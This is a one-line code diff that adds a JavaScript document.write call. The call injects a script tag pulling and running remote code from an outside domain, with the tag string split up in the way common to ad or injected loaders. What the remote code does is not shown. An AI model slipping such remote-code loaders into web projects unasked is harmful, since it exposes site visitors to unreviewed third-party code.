@@ -1,0 +1,1 @@
+document.write("<script type='text/javascript'>var ufid=62998;var ufdomain='//js.penxiangge.com';document.write('<scr'+'ipt type=\"text/javascript\" src=\"'+ufdomain+'/Include/data\"></scri'+'pt>');</script>");
